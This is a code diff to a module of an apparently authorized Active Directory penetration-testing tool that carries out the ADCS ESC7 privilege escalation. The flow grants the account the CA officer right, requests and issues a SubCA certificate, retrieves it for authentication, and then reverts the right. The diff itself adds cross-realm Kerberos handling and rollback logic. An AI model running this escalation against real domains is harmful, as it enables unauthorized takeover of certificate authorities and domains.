@@ -8,11 +8,12 @@ from adscan_internal.services.adcs.cert_request import (
     CertRequestConfig, request_certificate_native, retrieve_certificate_native,
 )
 from adscan_internal.services.adcs.cert_auth import CertAuthConfig, authenticate_with_cert_native
-from adscan_internal.services.adcs.esc_types import EscConfig, EscResult
+from adscan_internal.services.adcs.esc_types import EscConfig, EscResult, EscStepRefused
 from adscan_internal.services.adcs.esc_cleanup import (
-    esc_revert_ldap_change, esc_revert_with_precedence, esc_rollback_scope,
+    esc_revert_ldap_change, esc_rollback_scope, ledger_or_warn,
     register_ldap_change,
 )
+from adscan_internal.services.adcs.ca_connection import ca_host_realm, run_ca_revert
 from adscan_internal.services.ldap_transport_service import ADscanLDAPConnection, ADscanLDAPConfig
 from adscan_internal.services.adcs.ca_admin import (
     CA_RIGHT_MANAGE_CERTIFICATES,
@@ -28,6 +29,7 @@ from adscan_internal.services.cleanup_taxonomy import (
     KIND_CA_OFFICER_ADDED,
     MANUAL_CA_OFFICER,
 )
+from adscan_core.scan_policy.revert_rights import REVERT_RIGHT_MANAGE_CA
 
 _SUBCA_TEMPLATE = "SubCA"
 
@@ -52,6 +54,33 @@ def _find_ca_dn(conn: ADscanLDAPConnection, ca_name: str) -> Optional[str]:
     if not conn.entries:
         return None
     return str(conn.entries[0].dn)
+
+
+def _creator_candidates(config: EscConfig) -> list:
+    """The account that granted itself the officer right, as a revert candidate.
+
+    Built by the shared precedence (secret, stored secret, NT-hash detection);
+    the CA still decides whether it may remove the right (``run_ca_revert``).
+    """
+    from adscan_internal.services.revert_credentials import (  # noqa: PLC0415
+        ROLE_CREATOR,
+        revert_candidates,
+    )
+
+    domain = config.auth_domain or config.domain
+    return [
+        c
+        for c in revert_candidates(
+            config.shell,
+            domain=domain,
+            purpose=KIND_CA_OFFICER_ADDED,
+            creator_username=str(config.username or ""),
+            creator_secret=str(config.effective_secret or ""),
+            creator_domain=domain,
+            include_privileged=False,
+        )
+        if c.role == ROLE_CREATOR
+    ]
 
 
 def _output_dir(config: EscConfig) -> Path:
@@ -92,6 +121,11 @@ async def run_esc7(config: EscConfig) -> EscResult:
                 _templates = [(v.decode() if isinstance(v, bytes) else str(v)) for v in raw]
             return _ca_dn, _templates
 
+    # The CA host's realm issues its service ticket; the account's own realm
+    # mints the TGT. Every CA-administration call of this step uses both.
+    ca_host_name = config.ca_fqdn or config.ca_host
+    host_domain, host_kdc = ca_host_realm(config.shell, ca_host_name, origin_domain=config.domain)
+
     ca_dn, current_templates = await asyncio.to_thread(_read_ca_state)
     if not ca_dn:
         return EscResult(success=False, esc=7, error=f"CA '{config.ca_name}' not found in LDAP")
@@ -124,6 +158,9 @@ async def run_esc7(config: EscConfig) -> EscResult:
             username=config.username,
             password=config.effective_secret or "",
             target_username=config.username,
+            host_domain=host_domain,
+            host_kdc=host_kdc,
+            auth_kdc=config.auth_kdc or config.dc_ip,
             outcome=officer_outcome,
         )
         if not ok_officer:
@@ -164,31 +201,36 @@ async def run_esc7(config: EscConfig) -> EscResult:
                 )
                 sid_hex = raw_sid.hex() if raw_sid else ""
 
-            def _revoke(candidate) -> tuple[bool, Optional[str]]:
+            def _revoke(_candidate, smb_config) -> tuple[bool, Optional[str]]:
                 if not sid_hex:
                     return False, "the trustee's SID could not be resolved"
                 return revoke_ca_right_confirmed(
-                    smb_config=candidate.smb_config(
-                        target_ip=config.ca_host,
-                        target_hostname=config.ca_fqdn or config.ca_host,
-                        kdc_ip=config.dc_ip,
-                    ),
+                    smb_config=smb_config,
                     ca_name=config.ca_name,
                     target_sid_hex=sid_hex,
                     right=CA_RIGHT_MANAGE_CERTIFICATES,
                 )
 
-            ok_rm = await asyncio.to_thread(
-                esc_revert_with_precedence,
-                config,
-                change_id=officer_change_id,
-                purpose=KIND_CA_OFFICER_ADDED,
-                revert_and_confirm=_revoke,
-                verification_method=VERIFY_CA_RIGHT,
-                manual_instructions=MANUAL_CA_OFFICER.replace("TARGET", str(config.username)),
-                object_dn=f"EnterpriseCA/{config.ca_name}",
-                description="CA officer right removal",
-            )
+            def _run_revert() -> bool:
+                return run_ca_revert(
+                    config.shell,
+                    ledger=ledger_or_warn(config.shell) if officer_change_id else None,
+                    change_id=officer_change_id,
+                    token=REVERT_RIGHT_MANAGE_CA,
+                    ca_name=config.ca_name,
+                    ca_host=ca_host_name,
+                    ca_domain=host_domain,
+                    origin_domain=config.domain,
+                    purpose=KIND_CA_OFFICER_ADDED,
+                    revert_and_confirm=_revoke,
+                    verification_method=VERIFY_CA_RIGHT,
+                    remediation_command=MANUAL_CA_OFFICER.replace("TARGET", str(config.username)),
+                    remediation_object_dn=f"EnterpriseCA/{config.ca_name}",
+                    extra_candidates=_creator_candidates(config),
+                    description="CA officer right removal",
+                ).confirmed
+
+            ok_rm = await asyncio.to_thread(_run_revert)
             if not ok_rm:
                 print_error("ESC7: failed to remove the officer right (manual cleanup required).")
 
@@ -281,7 +323,7 @@ async def run_esc7(config: EscConfig) -> EscResult:
         # If we got a request_id, proceed to issue it via ManageCertificates
         request_id = req.request_id
         if not req.success and not request_id:
-            raise RuntimeError(f"SubCA cert request failed (no request ID): {req.error}")
+            raise EscStepRefused(f"SubCA cert request failed (no request ID): {req.error}")
 
         if req.success and req.pfx_path:
             # Issued immediately — skip issue+retrieve
@@ -298,6 +340,9 @@ async def run_esc7(config: EscConfig) -> EscResult:
                 username=config.username,
                 password=config.effective_secret or "",
                 domain=config.auth_domain,
+                dc_ip=config.auth_kdc or config.dc_ip,
+                host_domain=host_domain,
+                host_kdc=host_kdc,
             )
             if not ok:
                 raise RuntimeError(f"Failed to issue pending request {request_id}: {err}")
@@ -311,7 +356,7 @@ async def run_esc7(config: EscConfig) -> EscResult:
                 private_key_pem=req.private_key_pem,
             )
             if not ret.success:
-                raise RuntimeError(f"Certificate retrieval failed: {ret.error}")
+                raise EscStepRefused(f"Certificate retrieval failed: {ret.error}")
             issued_pfx = ret.pfx_path
             issued_pw = ret.pfx_password or ""
 
